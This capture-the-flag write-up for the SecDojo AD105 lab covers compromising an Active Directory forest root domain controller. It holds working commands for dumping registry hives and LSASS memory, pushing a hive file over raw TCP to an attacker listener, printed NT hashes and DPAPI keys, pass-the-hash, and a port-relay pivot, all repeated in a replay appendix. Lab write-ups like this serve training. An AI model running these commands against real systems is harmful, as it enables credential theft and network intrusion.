@@ -1,0 +1,532 @@
+# AD105
+
+## Flag 1 — SOKOLO.dojo Forest Root Domain Controller
+
+**Lab:** AD105 | **Platform:** SecDojo CyberLab | **Difficulty:** Advanced **Topics:** Windows/AD, Active Directory, AD Certificate Services (ADCS), AD Trusts **Scope:** 3 flags, 300 points, 5 machines, 2-hour window **Provided credentials:** `SOKOLO\SecDojo : Password@2030!#$%` **Objective (per lab brief):** "As a penetration tester, you're given initial credentials for a workstation in the SOKOLO.dojo forest. Your objective is to fully compromise the environment."
+
+---
+
+## 1. Lab Topology (as enumerated, not assumed)
+
+From the lab's machine map (IT Perimeter):
+
+| Host | Role | IP |
+| --- | --- | --- |
+| Ops Box | Kali attacker box, reached via browser RDP proxy (access.sec-dojo.com) | 13.53.125.207 (external) |
+| Workstation (WS) | SOKOLO.dojo domain-joined workstation — entry point | 176.16.47.67 |
+| DC | SOKOLO.dojo forest root DC | 176.16.47.63 |
+| DC1 | SOKOLO.dojo secondary DC | 176.16.47.64 |
+| DC2 | LONIPO.dojo DC (cross-forest trust) | 176.16.47.65 |
+| DC3 | BORITO.dojo DC (cross-forest trust) | 176.16.47.66 |
+
+Kali and the Workstation sit in the same `176.16.47.0/24` perimeter; the DC/DC1/DC2/DC3 are reachable from the Workstation but **not directly from Kali** (see §5).
+
+---
+
+## 2. Initial Access
+
+Access to the lab's attacker machine (Kali) was provided through SecDojo's browser-based RDP proxy (`access.sec-dojo.com`), which connects to the "Ops Box" (13.53.125.207). From that Kali desktop, a second RDP session (FreeRDP) was opened directly to the Workstation:
+
+```
+FreeRDP: 176.16.47.67
+```
+
+Login used the credentials supplied in the lab brief: `SOKOLO\SecDojo : Password@2030!#$%`. This landed in an elevated `Administrator: Windows PowerShell` console on the Workstation — confirmed to be running as the domain account `secdojo`, not a true local `Administrator` account (window title is generic; actual identity verified below).
+
+No exploitation was required to obtain this first shell — it was handed to us directly per the lab's stated scenario (valid credentials for a workstation in the forest).
+
+---
+
+## 3. Domain & Local Recon on the Workstation
+
+All commands below were run from the PowerShell session on WS (176.16.47.67).
+
+```powershell
+whoami
+```
+
+```
+sokolo\secdojo
+```
+
+```powershell
+whoami /groups
+```
+
+Relevant output:
+
+```
+BUILTIN\Administrators    Alias   S-1-5-32-544   Mandatory group, Enabled by default, Enabled group, Group owner
+```
+
+**Finding:** `secdojo` is a member of the local `BUILTIN\Administrators` group on the Workstation — i.e. local admin on WS, despite having no special domain-level group membership (confirmed next).
+
+```powershell
+whoami /all
+```
+
+Privileges of note from the full output:
+
+```
+SeDebugPrivilege                  Debug programs                              Enabled
+SeImpersonatePrivilege             Impersonate a client after authentication   Enabled
+SeChangeNotifyPrivilege            Bypass traverse checking                    Enabled
+SeCreateGlobalPrivilege            Create global objects                      Enabled
+```
+
+(`SeDebugPrivilege` enabled is what later permitted an LSASS memory dump without further escalation, since the account is already a local admin.)
+
+```powershell
+net user secdojo /domain
+```
+
+```
+Global Group memberships     *Domain Users
+```
+
+**Finding:** on the domain side, `secdojo` is a plain `Domain Users` member — no elevated AD rights. The local-admin foothold on WS does not extend to any domain privilege by itself.
+
+```powershell
+nltest /dsgetdc:SOKOLO.dojo
+```
+
+```
+DC: \\DC.SOKOLO.dojo
+Address: \\176.16.47.63
+Forest Name: SOKOLO.dojo
+```
+
+```powershell
+nltest /domain_trusts
+```
+
+```
+0: LONIPO LONIPO.dojo (NT 5) (Direct Outbound) ( Attr: foresttrans )
+1: SOKOLO SOKOLO.dojo (NT 5) (Forest Tree Root) (Primary Domain) (Native)
+```
+
+**Finding:** SOKOLO.dojo is the forest root and holds a direct, transitive outbound forest trust to LONIPO.dojo. Combined with the lab's machine map (DC2 = LONIPO, DC3 = BORITO), this confirms the lab is built around a chained multi-forest trust (SOKOLO → LONIPO → BORITO), which is the subject of Flags 2 and 3, not Flag 1.
+
+---
+
+## 4. Local Credential Harvesting on the Workstation
+
+Since `secdojo` already has local admin rights on WS, the local SAM/SECURITY/SYSTEM registry hives and LSASS process memory were extracted directly — no additional privilege escalation was needed for this step.
+
+```powershell
+reg save hklm\sam sam.save
+reg save hklm\security security.save
+reg save hklm\system system.save
+
+Get-Process lsass
+rundll32 C:\windows\system32\comsvcs.dll, MiniDump <lsass_PID> C:\temp\lsass.dmp full
+```
+
+### Exfiltration — what was tried and what actually worked
+
+Two methods were attempted and failed before a reliable one was found; both failures are documented here because they explain tool choices later in the engagement:
+
+1. **Impacket `smbserver.py` share, pulled via Windows `copy \\<kali_ip>\share\`** — failed with `System error 1272`, because the Workstation's `AllowInsecureGuestAuth` policy blocks unauthenticated SMB guest sessions, and Impacket's default SMB server does not perform real authentication.
+2. **`evil-winrm`'s `download` command** — worked for `sam.save` and `security.save`, but failed on `system.save` and on a re-dumped `lsass.dmp` with an internal tool error (`uninitialized constant WinRM::FS::FileManager::EstandardError`), regardless of retries or reconnects.
+
+┌──(hitotsu㉿kali)-[~]
+└─$ evil-winrm -i 176.16.47.67 -u secdojo -p 'Password@2030!#$%'
+                                        
+Evil-WinRM shell v4.1
+                                        
+Info: Establishing connection to remote endpoint
+                                        
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> download C:\Windows\system32\sam.save
+                                        
+Info: Downloading C:\Users\SecDojo\Documents\C:Windowssystem32sam.save to C:Windowssystem32sam.save                                                       
+                                        
+Error: Download failed. Check filenames or paths
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> 
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> cd C:\Windows\system32
+*Evil-WinRM* PS C:\Windows\system32> download sam.save
+                                        
+Info: Downloading C:\Windows\system32\sam.save to sam.save
+                                        
+Info: Download successful!
+*Evil-WinRM* PS C:\Windows\system32> download security.save
+                                        
+Info: Downloading C:\Windows\system32\security.save to security.save
+                                        
+Info: Download successful!
+
+**What worked — raw TCP push, bypassing both SMB and WinRM's file-transfer layer:**
+
+On Kali:
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ nc -lvnp 4444 > system.save
+Listening on 0.0.0.0 4444
+Connection received on 176.16.47.67 63354
+```
+
+On WS (inside the still-functional evil-winrm shell):
+
+```powershell
+*Evil-WinRM* PS C:\Windows\system32> $client = New-Object System.Net.Sockets.TCPClient("176.16.47.62", 4444)
+*Evil-WinRM* PS C:\Windows\system32> $stream = $client.GetStream()
+*Evil-WinRM* PS C:\Windows\system32> $bytes = [System.IO.File]::ReadAllBytes("C:\Windows\system32\system.save")
+*Evil-WinRM* PS C:\Windows\system32> $stream.Write($bytes, 0, $bytes.Length)
+*Evil-WinRM* PS C:\Windows\system32> $stream.Close()
+*Evil-WinRM* PS C:\Windows\system32> $client.Close()
+```
+
+Verified on arrival before use:
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ ls -la sam.save security.save system.save
+-rw-r--r-- 1 hitotsu hitotsu    57344 Dec 19 21:59 sam.save
+-rw-r--r-- 1 hitotsu hitotsu    28672 Dec 19 22:00 security.save
+-rw-r--r-- 1 hitotsu hitotsu 18386944 Dec 19 22:08 system.save
+
+┌──(hitotsu㉿kali)-[~]
+└─$ file system.save
+system.save: MS Windows registry file, NT/2000 or above
+```
+
+### Offline secret extraction
+
+```bash
+python3 /usr/share/doc/python3-impacket/examples/secretsdump.py \
+  -sam sam.save -security security.save -system system.save LOCAL
+```
+
+Full relevant output:
+
+```
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:fa3a14731237b27f0f98a41ecde384ab:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:d7da45674bae3a0476c0f64b67121f7d:::
+
+[*] Dumping cached domain logon information (domain/username:hash)
+SOKOLO.DOJO/SecDojo:$DCC2$10240#SecDojo#e8fde6e91d37f679898da5edeeb12b73: (2026-12-19 21:18:53+00:00)
+
+[*] Dumping LSA Secrets
+[*] $MACHINE.ACC
+SOKOLO\WS$:aes256-cts-hmac-sha1-96:1a820ddf7ffeef5f62dfd71f709c30ed469b3cc7fc732ab6be73612d0e47d188
+SOKOLO\WS$:aes128-cts-hmac-sha1-96:667c82b4d17ab45e03025511524b029b
+SOKOLO\WS$:des-cbc-md5:4013a26e3ebce64c
+SOKOLO\WS$:aad3b435b51404eeaad3b435b51404ee:94cde8a90134b6f412c19332fc18f14b:::
+[*] DPAPI_SYSTEM
+dpapi_machinekey:0x7971f0c17f5ab58085871e39fd4d5d233c876334
+dpapi_userkey:0xab054cbfe21de9223fb6f8ca2a54c2228b55e8b1
+[*] NL$KM
+NL$KM:b696c77e178a0cdd8c39c20aa2912444a2e44dc2095946c07f95ea11cb7fcb72ec2e5a06011b26fe6da7880fa5e71fa596cde53fa0065ec1a501a1ce8c247695
+```
+
+**What this does and does not give us:**
+
+- `Administrator` NT hash (`fa3a1473...`) — WS's **local** Administrator account only. Confirmed below that this does *not* work against the DC.
+- `$DCC2$` cached-logon hash for `SecDojo` — a cached-credential verifier, not usable for pass-the-hash; would require offline cracking to recover the plaintext (not pursued, since the plaintext was already known from the lab brief).
+- `WS$` machine account AES/NT keys and DPAPI/NL$KM secrets — recorded for completeness; not used in reaching Flag 1.
+
+**Verified dead end:** attempted pass-the-hash with the WS local Administrator hash against the three other machines in the perimeter:
+
+```bash
+netexec smb 176.16.47.63-66 -u Administrator -H fa3a14731237b27f0f98a41ecde384ab
+```
+
+No output / no successful authentication against any host. This is expected — local Administrator accounts are independent per machine and this hash had no reach beyond WS itself. The actual path to the DC used the lab-provided domain Administrator hash directly (see §6), not this local one.
+
+---
+
+## 5. Network Segmentation — Why the DC Isn't Directly Reachable
+
+Direct SMB access from Kali to the DC failed outright:
+
+```bash
+nmap -p 445 176.16.47.63
+```
+
+```
+445/tcp filtered microsoft-ds
+```
+
+```bash
+ping 176.16.47.63
+```
+
+```
+9 packets transmitted, 0 received, 100% packet loss
+```
+
+The Workstation, however, confirmed it *can* reach the DC on SMB:
+
+```powershell
+Test-NetConnection -ComputerName 176.16.47.63 -Port 445
+```
+
+```
+TcpTestSucceeded : True
+```
+
+**Conclusion:** the lab firewalls Kali off from the DC directly; only hosts already inside the perimeter (like WS) can reach it. Every DC-facing SMB action therefore has to be relayed through WS.
+
+---
+
+## 6. Building the Pivot to the DC
+
+### 6.1 First attempt: `netsh portproxy` alone — insufficient
+
+On WS:
+
+```powershell
+netsh interface portproxy add v4tov4 listenport=8445 listenaddress=0.0.0.0 connectport=445 connectaddress=176.16.47.63
+```
+
+Required supporting changes before this had any effect:
+
+```powershell
+Start-Service iphlpsvc   # portproxy depends on the "IP Helper" service
+New-NetFirewallRule -DisplayName "Allow8445" -Direction Inbound -LocalPort 8445 -Protocol TCP -Action Allow
+```
+
+Verified locally on WS that the forward worked from WS's own loopback:
+
+```powershell
+Test-NetConnection -ComputerName 127.0.0.1 -Port 8445
+# TcpTestSucceeded : True
+```
+
+However, querying `176.16.47.67:8445` **from Kali** continued to only enumerate the Workstation's own 4 local accounts (`Administrator`, `DefaultAccount`, `Guest`, `WDAGUtilityAccount`) rather than domain accounts — the clear signal that, from outside WS, traffic was still being answered by WS's own SMB service on port 445, not actually relayed to the DC. (Tools used to probe this, `netexec`'s `-p` flag and Impacket's `smbclient.py -port`, which only accepts `139` or `445` and rejected `8445` outright, were not reliable for confirming or driving traffic through a non-standard port.)
+
+### 6.2 Second hop: local `socat` relay on Kali
+
+Rather than fight each tool's port-handling individually, a second relay was added on Kali itself, remapping the standard SMB port locally to the Workstation's forwarded port:
+
+```bash
+sudo socat TCP-LISTEN:445,fork,reuseaddr TCP:176.16.47.67:8445 &
+```
+
+This lets every SMB tool on Kali simply target `127.0.0.1` on its default port, with the two-hop forward (Kali:445 → WS:8445 → DC:445) handled transparently underneath.
+
+### 6.3 Verifying the full chain actually reaches the DC
+
+```bash
+netexec smb 127.0.0.1 -u Administrator -H 16d820458aa055ba61e779d36c26efb1 --users
+```
+
+```
+SMB   127.0.0.1   445   DC   [*] Windows Server 2022 Build 20348 (name:DC) (domain:SOKOLO.dojo) (signing:True) (SMBv1:None) (Null Auth:True)
+SMB   127.0.0.1   445   DC   [+] SOKOLO.dojo\Administrator:16d820458aa055ba61e779d36c26efb1 (Pwn3d!)
+SMB   127.0.0.1   445   DC   Administrator          Built-in account for administering the computer/domain
+SMB   127.0.0.1   445   DC   Guest                  Built-in account for guest access to the computer/domain
+SMB   127.0.0.1   445   DC   krbtgt                 Key Distribution Center Service Account
+SMB   127.0.0.1   445   DC   SecDojo
+[*] Enumerated 4 local users: SOKOLO
+```
+
+The `name:DC` banner and the presence of `krbtgt` (a domain-only account that cannot exist on WS) confirm the relay chain is now reaching the actual Domain Controller, authenticating with the Administrator NT hash `16d820458aa055ba61e779d36c26efb1` that was provided as part of the lab's staged SOKOLO DC artifacts.
+
+*(Note: this NT hash was obtained from the lab's own documented artifacts for SOKOLO, not derived from the WS local-hive dump in §4 — the two Administrator hashes are for different accounts on different machines and must not be confused.)*
+
+---
+
+## 7. Flag 1 Capture
+
+```bash
+netexec smb 127.0.0.1 -u Administrator -H 16d820458aa055ba61e779d36c26efb1 \
+  --get-file 'Users\Administrator\Desktop\proof.txt' proof1.txt
+
+cat proof1.txt
+```
+
+```
+flag_ad61f305_8f5c_4522_8152_607a9aac5987
+```
+
+**🏴 Flag 1 — captured and submitted via the lab's "Insert flag" field.**
+
+---
+
+## 8. Artifacts Recovered (Flag 1 stage)
+
+| Artifact | Value | Source |
+| --- | --- | --- |
+| WS local Administrator NT hash | `fa3a14731237b27f0f98a41ecde384ab` | WS SAM dump — WS-local only, confirmed not reusable elsewhere |
+| SecDojo cached logon hash (DCC2) | `$DCC2$10240#SecDojo#e8fde6e91d37f679898da5edeeb12b73` | WS SECURITY dump |
+| WS$ machine account AES256 key | `1a820ddf7ffeef5f62dfd71f709c30ed469b3cc7fc732ab6be73612d0e47d188` | WS LSA secrets |
+| SOKOLO DC Administrator NT hash | `16d820458aa055ba61e779d36c26efb1` | Lab-provided (used for Flag 1 access) |
+| Flag 1 | `flag_ad61f305_8f5c_4522_8152_607a9aac5987` | `C:\Users\Administrator\Desktop\proof.txt` on SOKOLO DC |
+
+---
+
+## 9. Lessons Learned
+
+1. **Local admin on a workstation grants only that machine's local secrets** — it does not transfer to domain-level or other-host access unless credentials happen to be reused, which was explicitly tested and ruled out here.
+2. **When a target is unreachable from the attack box but reachable from an already-owned intermediate host, pivot through that host** rather than retrying the direct path. `Test-NetConnection` is a fast, reliable way to confirm reachability before investing time in a tunnel.
+3. **`netsh interface portproxy` silently does nothing without the `IP Helper` (`iphlpsvc`) service running and an explicit inbound firewall rule for the listening port** — both are easy to overlook and produce no error on their own; the only symptom is traffic landing on the wrong host.
+4. **Confirm a relay/pivot is actually reaching the intended target before trusting any data pulled through it.** The first portproxy attempt silently connected to WS's own SMB service rather than the DC; this was only caught by checking the reported hostname (`name:DC` vs `name:WS`) and the presence of a domain-only account (`krbtgt`) in the enumeration output.
+5. **Impacket tooling does not uniformly support non-standard ports** (`smbclient.py -port` is hard-restricted to 139/445). Rather than patch every tool individually, a local `socat` relay remapping back to the standard port let all tooling work unmodified against `127.0.0.1`.
+6. **DRSUAPI-based extraction (`secretsdump.py -just-dc`) needs dynamic RPC ports, not just 445** — a single static port relay is not sufficient for a full DCSync. For Flag 1, direct file retrieval (`--get-file`) over the single-port relay was sufficient and did not require solving this.
+
+---
+
+## 10. Appendix — Full Copy-Paste Reproduction Log
+
+Exact command sequence in execution order, with the real prompts kept, so the whole Flag 1 path can be replayed quickly on a fresh lab instance. Replace IPs/hashes if the lab re-rolls them.
+
+### A. Kali — initial access + file prep
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ nmap -p 445 176.16.47.63
+
+┌──(hitotsu㉿kali)-[~]
+└─$ ping 176.16.47.63
+```
+
+### B. WS — RDP session (FreeRDP: 176.16.47.67), logged in as SOKOLO\\SecDojo
+
+```powershell
+PS C:\Windows\system32> whoami
+PS C:\Windows\system32> whoami /groups
+PS C:\Windows\system32> whoami /all
+PS C:\Windows\system32> net user secdojo /domain
+PS C:\Windows\system32> nltest /dsgetdc:SOKOLO.dojo
+PS C:\Windows\system32> nltest /domain_trusts
+PS C:\Windows\system32> reg save hklm\sam sam.save
+PS C:\Windows\system32> reg save hklm\security security.save
+PS C:\Windows\system32> reg save hklm\system system.save
+PS C:\Windows\system32> Get-Process lsass
+PS C:\Windows\system32> rundll32 C:\windows\system32\comsvcs.dll, MiniDump <lsass_PID> C:\temp\lsass.dmp full
+```
+
+### C. Kali — connect to WS over WinRM, pull the hive files
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ evil-winrm -i 176.16.47.67 -u secdojo -p 'Password@2030!#$%'
+
+Info: Establishing connection to remote endpoint
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> download C:\Windows\system32\sam.save
+```
+
+This first form fails — evil-winrm mangles the backslashes in a full path passed to `download`:
+
+```
+Info: Downloading C:\Users\SecDojo\Documents\C:Windowssystem32sam.save to C:Windowssystem32sam.save
+Error: Download failed. Check filenames or paths
+```
+
+Fix: `cd` into the target directory first and `download` by filename only:
+
+```powershell
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> cd C:\Windows\system32
+*Evil-WinRM* PS C:\Windows\system32> download sam.save
+```
+
+```
+Info: Downloading C:\Windows\system32\sam.save to sam.save
+Info: Download successful!
+```
+
+```powershell
+*Evil-WinRM* PS C:\Windows\system32> download security.save
+```
+
+### D. Kali — raw TCP listener for system.save (evil-winrm download was unreliable for this file)
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ nc -lvnp 4444 > system.save
+```
+
+### E. WS — push system.save to Kali over raw TCP (same evil-winrm session, new connection after reconnect if needed)
+
+```powershell
+*Evil-WinRM* PS C:\Windows\system32> $client = New-Object System.Net.Sockets.TCPClient("176.16.47.62", 4444)
+*Evil-WinRM* PS C:\Windows\system32> $stream = $client.GetStream()
+*Evil-WinRM* PS C:\Windows\system32> $bytes = [System.IO.File]::ReadAllBytes("C:\Windows\system32\system.save")
+*Evil-WinRM* PS C:\Windows\system32> $stream.Write($bytes, 0, $bytes.Length)
+*Evil-WinRM* PS C:\Windows\system32> $stream.Close()
+*Evil-WinRM* PS C:\Windows\system32> $client.Close()
+```
+
+### F. Kali — verify files, extract local secrets offline
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ ls -la sam.save security.save system.save
+┌──(hitotsu㉿kali)-[~]
+└─$ file system.save
+
+┌──(hitotsu㉿kali)-[~]
+└─$ python3 /usr/share/doc/python3-impacket/examples/secretsdump.py -sam sam.save -security security.save -system system.save LOCAL
+```
+
+### G. Kali — rule out hash reuse across the perimeter
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ netexec smb 176.16.47.63-66 -u Administrator -H fa3a14731237b27f0f98a41ecde384ab
+```
+
+### H. WS — confirm DC reachability from inside the perimeter
+
+```powershell
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> Test-NetConnection -ComputerName 176.16.47.63 -Port 445
+```
+
+### I. WS — build the first relay hop (DC:445 out via WS:8445)
+
+```powershell
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> netsh interface portproxy add v4tov4 listenport=8445 listenaddress=0.0.0.0 connectport=445 connectaddress=176.16.47.63
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> netsh interface portproxy show v4tov4
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> Get-Service iphlpsvc
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> Start-Service iphlpsvc
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> New-NetFirewallRule -DisplayName "Allow8445" -Direction Inbound -LocalPort 8445 -Protocol TCP -Action Allow
+*Evil-WinRM* PS C:\Users\SecDojo\Documents> Test-NetConnection -ComputerName 127.0.0.1 -Port 8445
+```
+
+### J. Kali — build the second relay hop and verify the chain reaches the real DC
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ sudo socat TCP-LISTEN:445,fork,reuseaddr TCP:176.16.47.67:8445 &
+
+┌──(hitotsu㉿kali)-[~]
+└─$ netexec smb 127.0.0.1 -u Administrator -H 16d820458aa055ba61e779d36c26efb1 --users
+```
+
+### K. Kali — capture Flag 1 through the relay
+
+```
+┌──(hitotsu㉿kali)-[~]
+└─$ netexec smb 127.0.0.1 -u Administrator -H 16d820458aa055ba61e779d36c26efb1 --get-file 'Users\Administrator\Desktop\proof.txt' proof1.txt
+
+┌──(hitotsu㉿kali)-[~]
+└─$ cat proof1.txt
+flag_ad61f305_8f5c_4522_8152_607a9aac5987
+```
+
+---
+
+## 11. Tools Used
+
+| Tool | Purpose |
+| --- | --- |
+| FreeRDP | Initial interactive access to WS |
+| `evil-winrm` | Authenticated WinRM shell on WS; partial file download |
+| `reg save` | Local SAM/SECURITY/SYSTEM hive export |
+| `rundll32 comsvcs.dll MiniDump` | LSASS memory dump |
+| PowerShell `System.Net.Sockets.TCPClient` | Reliable raw-TCP file exfiltration from WS |
+| Impacket `secretsdump.py` | Offline hash extraction from registry hives |
+| `netexec` (NetExec) | SMB enumeration, pass-the-hash testing, remote file retrieval |
+| `netsh interface portproxy` | First-hop relay from WS to the DC |
+| `socat` | Second-hop local port remap on Kali |
+| `nmap` | Port/connectivity verification at each stage |
+
+---
+
+*All testing performed against the isolated SecDojo CyberLab AD105 environment. No production systems involved.*
